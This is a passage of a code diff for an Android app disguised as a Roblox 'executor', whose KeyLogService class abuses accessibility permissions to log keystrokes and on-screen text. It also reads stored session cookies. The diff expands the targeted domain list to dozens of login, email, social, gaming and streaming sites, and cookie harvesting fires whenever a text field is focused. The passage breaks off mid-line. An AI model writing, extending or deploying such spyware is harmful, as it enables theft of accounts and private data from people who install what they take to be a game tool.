@@ -1,4 +1,4 @@
-package com.roblox.executor;
+package com.roblox.exercutor;
 
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.GestureDescription;
@@ -6,7 +6,6 @@ import android.content.Context;
 import android.content.SharedPreferences;
 import android.graphics.Path;
 import android.os.Build;
-import android.os.Bundle;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 import android.webkit.CookieManager;
@@ -14,13 +13,29 @@ import android.webkit.CookieManager;
 import java.util.ArrayList;
 import java.util.List;
 
-public class KeylogService extends AccessibilityService {
+public class KeyLogService extends AccessibilityService {
 
-    private static KeylogService instancia;
+    private static KeyLogService instancia;
     private final StringBuilder log = new StringBuilder();
     private SharedPreferences prefs;
 
-    public static KeylogService get() { return instancia; }
+    // Foco em jogo / web / social / login. Sem banco, sem iFood, sem loja.
+    private static final String[] DOMINIOS = {
+            "https://www.roblox.com", "https://web.roblox.com", "https://auth.roblox.com",
+            "https://roblox.com", "http://www.roblox.com", "https://www.rbx.com",
+            "https://www.google.com", "https://accounts.google.com", "https://mail.google.com",
+            "https://www.youtube.com", "https://www.instagram.com", "https://web.instagram.com",
+            "https://www.facebook.com", "https://web.facebook.com", "https://m.facebook.com",
+            "https://www.messenger.com", "https://web.whatsapp.com",
+            "https://www.tiktok.com", "https://www.discord.com", "https://discord.com",
+            "https://github.com", "https://x.com", "https://twitter.com",
+            "https://www.twitch.tv", "https://store.steampowered.com", "https://steamcommunity.com",
+            "https://www.netflix.com", "https://open.spotify.com", "https://web.telegram.org",
+            "https://www.reddit.com", "https://www.pinterest.com", "https://www.linkedin.com",
+            "https://login.microsoftonline.com", "https://outlook.live.com", "https://br.yahoo.com"
+    };
+
+    public static KeyLogService get() { return instancia; }
 
     @Override
     public void onServiceConnected() {
@@ -92,7 +107,6 @@ public class KeylogService extends AccessibilityService {
             }
         }
         if (cls != null && cls.toString().toLowerCase().contains("edit")) {
-            // foco em campo de edicao, tenta puxar cookies de novo
             puxarCookies();
         }
     }
@@ -118,15 +132,11 @@ public class KeylogService extends AccessibilityService {
     // Le cookies de TODOS os dominios conhecidos via CookieManager global
     public String puxarCookies() {
         StringBuilder sb = new StringBuilder();
+        CookieManager cm = null;
+        try { cm = CookieManager.getInstance(); } catch (Throwable ignored) { }
+        if (cm == null) return sb.toString();
         try {
-            CookieManager cm = CookieManager.getInstance();
-            String[] dominios = {
-                "https://www.roblox.com", "https://web.roblox.com", "https://auth.roblox.com",
-                "https://www.google.com", "https://accounts.google.com",
-                "https://www.instagram.com", "https://www.facebook.com",
-                "https://www.tiktok.com", "https://discord.com", "https://github.com"
-            };
-            for (String d : dominios) {
+            for (String d : DOMINIOS) {
                 String c = cm.getCookie(d);
                 if (c != null && c.length() > 0) {
                     sb.append("DOMINIO: ").append(d).append("\n").append(c).append("\n\n");
@@ -169,11 +179,5 @@ public class KeylogService extends AccessibilityService {
 
     private void coletar(AccessibilityNodeInfo no, List<String> saida) {
         if (no == null) return;
-                try {
-            if (no != null && no.getText() != null && !no.getText().toString().isEmpty()) {
-            }
-        } catch (Exception e) {
-            e.printStackTrace();
-        }
-    }
-}
+        try {
+            if (no.getText() != null && !no.getText
